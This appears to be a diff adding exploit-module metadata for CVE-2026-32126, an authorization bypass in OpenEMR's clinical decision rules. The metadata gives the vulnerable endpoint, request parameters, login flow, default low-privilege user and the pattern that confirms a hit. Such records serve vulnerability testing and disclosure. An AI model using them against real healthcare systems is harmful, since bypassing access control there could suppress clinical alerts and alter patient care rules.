@@ -1,0 +1,35 @@
+{
+    "cve": "CVE-2026-32126",
+    "edb": "",
+    "module_type": "auxiliary",
+    "name": "OpenEMR prior to 8.0.0.1 Clinical Decision Rules Authorization Bypass",
+    "description": "Missing authorization (CWE-862) in OpenEMR prior to 8.0.0.1. ControllerRouter::route() enforces the admin/super ACL only when the CDR controller is 'review' or 'log' (shouldSkipAdminAcl). All other controllers (browse, detail, alerts, ajax, edit, add) skip the ACL check, so any authenticated user can reach admin-only clinical-decision-rules routes at interface/super/rules/index.php?action=<controller>!<action>, enabling suppression of CDS alerts and modification of clinical plans/rules.",
+    "author": "AMENDER / Rezwanul Haque",
+    "disclosure_date": "2026-03-11",
+    "poc_source": "synthesized",
+    "poc_url": "https://nvd.nist.gov/vuln/detail/CVE-2026-32126",
+    "poc_path": "data/pocs/synth_cve_2026_32126.py",
+    "references": [
+        ["CVE", "2026-32126"],
+        ["CWE", "862"],
+        ["URL", "https://nvd.nist.gov/vuln/detail/CVE-2026-32126"]
+    ],
+    "vuln_class": "authz_bypass",
+    "vuln_endpoint": "/interface/super/rules/index.php",
+    "vuln_method": "GET",
+    "csrf": false,
+    "vuln_params": {
+        "action": "browse"
+    },
+    "auth_endpoint": "/interface/main/main_screen.php?auth=login&site={{site}}",
+    "auth_method": "POST",
+    "confirm_pattern": "action=browse -> 200",
+    "fail_markers": ["login_screen.php", "authentication"],
+    "default_username": "lowpriv",
+    "default_password": "",
+    "default_site": "default",
+    "target_uri": "/",
+    "identity": "lowpriv",
+    "synthesized": true,
+    "_notes": "Routed to 8081 (7.0.4.0): in-range (<8.0.0.1) full build. Tested as low-priv. Differential confirm: action=review -> 403 AccessDenied (ACL enforced) vs action=browse -> 200 (ACL skipped) proves the inverted-boolean bug. Read-only GET. Two-phase login (token_main)."
+}
